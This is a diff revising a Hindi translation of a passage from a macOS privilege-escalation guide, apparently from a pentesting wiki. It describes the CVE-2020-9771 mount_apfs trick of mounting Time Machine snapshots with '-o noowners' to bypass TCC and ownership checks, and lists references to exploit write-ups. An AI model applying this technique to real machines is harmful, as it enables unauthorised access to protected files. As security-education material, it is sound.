+### <span class="translation-source-anchor" id="cve-2020-9771---mount_apfs-tcc-bypass-and-privilege-escalation"></span>CVE-2020-9771 - mount_apfs TCC बायपास और विशेषाधिकार वृद्धि
 
-**कोई भी user** (यहाँ तक कि unprivileged user भी) `-o noowners` के साथ Time Machine snapshot बना और mount कर सकता है, और उस snapshot की **सभी files तक पहुँच** हासिल कर सकता है; इससे live volume पर ownership checks bypass हो जाते हैं। इसके लिए ज़रूरी एकमात्र privilege यह है कि इस्तेमाल किए गए application (जैसे `Terminal`) के पास **Full Disk Access** (`kTCCServiceSystemPolicyAllfiles`) हो।
+**कोई भी उपयोगकर्ता** (यहाँ तक कि बिना विशेषाधिकार वाले उपयोगकर्ता भी) `-o noowners` के साथ Time Machine स्नैपशॉट बना और माउंट कर सकता है तथा उस स्नैपशॉट की **सभी फ़ाइलों तक पहुँच** प्राप्त कर सकता है, जिससे लाइव वॉल्यूम पर स्वामित्व जाँच को दरकिनार किया जा सकता है। केवल इतना विशेषाधिकार आवश्यक है कि उपयोग किए जा रहे ऐप्लिकेशन (जैसे `Terminal`) को **पूर्ण डिस्क पहुँच** (`kTCCServiceSystemPolicyAllfiles`) प्राप्त हो।
 
-Commands और पूरी व्याख्या TCC bypasses page में हैं:
+कमांड और पूरा स्पष्टीकरण TCC बायपास पेज पर हैं:
 
 {{#ref}}
 macos-security-protections/macos-tcc/macos-tcc-bypasses/README.md
 {{#endref}}
 
-## Sensitive Information
+## <span class="translation-source-anchor" id="sensitive-information"></span>संवेदनशील जानकारी
 
-यह privileges escalate करने में उपयोगी हो सकता है:
+इसका उपयोग विशेषाधिकार बढ़ाने के लिए किया जा सकता है:
 
 
 {{#ref}}
@@ -412,13 +412,13 @@ macos-files-folders-and-binaries/macos-sensitive-locations.md
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [Pentest Partners - 2025, Infostealer का वर्ष](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
-- [2] [CVE-2024-30165: macOS के लिए AWS Client VPN में Local Privilege Escalation](https://blog.emkay64.com/macos/CVE-2024-30165-finding-and-exploiting-aws-client-vpn-on-macos-for-local-privilege-escalation/)
-- [3] [CVE-2024-27822: macOS PackageKit Privilege Escalation](https://khronokernel.com/macos/2024/06/03/CVE-2024-27822.html)
+- [1] [Pentest Partners - 2025, इन्फ़ोस्टीलर का वर्ष](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
+- [2] [CVE-2024-30165: macOS के लिए AWS Client VPN में स्थानीय विशेषाधिकार वृद्धि](https://blog.emkay64.com/macos/CVE-2024-30165-finding-and-exploiting-aws-client-vpn-on-macos-for-local-privilege-escalation/)
+- [3] [CVE-2024-27822: macOS PackageKit में विशेषाधिकार वृद्धि](https://khronokernel.com/macos/2024/06/03/CVE-2024-27822.html)
 - [4] [TRAVERTINE: CVE-2025-24118](https://jprx.io/cve-2025-24118/)
-- [5] [Microsoft "Migraine" SIP bypass (CVE-2023-32369)](https://www.microsoft.com/en-us/security/blog/2023/05/30/new-macos-vulnerability-migraine-could-bypass-system-integrity-protection/)
-- [6] [Trellix Advanced Research Center - macOS और iOS में एक नई Privilege Escalation Bug Class (CVE-2023-23530/23531)](https://www.trellix.com/en-sg/blogs/research/trellix-advanced-research-center-discovers-a-new-privilege-escalation-bug-class-on-macos-and-ios/)
-- [7] [LaunchDaemon Hijacking: असुरक्षित folder permissions के ज़रिए privilege escalation और persistence](https://bradleyjkemp.dev/post/launchdaemon-hijacking/)
-- [8] [.localized directory के ज़रिए macOS LPE](https://theevilbit.github.io/posts/localized/)
-- [9] [Jamf Threat Labs - PamStealer: clipboard manager app का रूप धारण करने वाला macOS malware](https://www.jamf.com/blog/pamstealer-macos-infostealer-applescript-rust/)
-- [10] [Kaspersky Securelist - MacSync की गहन जाँच](https://securelist.com/macsync-new-version/121383/)
+- [5] [Microsoft "Migraine" SIP बायपास (CVE-2023-32369)](https://www.microsoft.com/en-us/security/blog/2023/05/30/new-macos-vulnerability-migraine-could-bypass-system-integrity-protection/)
+- [6] [Trellix Advanced Research Center - macOS और iOS पर विशेषाधिकार बढ़ाने वाले बग की एक नई श्रेणी (CVE-2023-23530/23531)](https://www.trellix.com/en-sg/blogs/research/trellix-advanced-research-center-discovers-a-new-privilege-escalation-bug-class-on-macos-and-ios/)
+- [7] [LaunchDaemon को हाइजैक करना: असुरक्षित फ़ोल्डर अनुमतियों के ज़रिए विशेषाधिकार वृद्धि और स्थायित्व](https://bradleyjkemp.dev/post/launchdaemon-hijacking/)
+- [8] [.localized डायरेक्टरी के ज़रिए macOS LPE](https://theevilbit.github.io/posts/localized/)
+- [9] [Jamf Threat Labs - PamStealer: क्लिपबोर्ड मैनेजर ऐप का रूप धारण करने वाला macOS मैलवेयर](https://www.jamf.com/blog/pamstealer-macos-infostealer-applescript-rust/)
+- [10] [Kaspersky Securelist - माइक्रोस्कोप के नीचे MacSync](https://securelist.com/macsync-new-version/121383/)
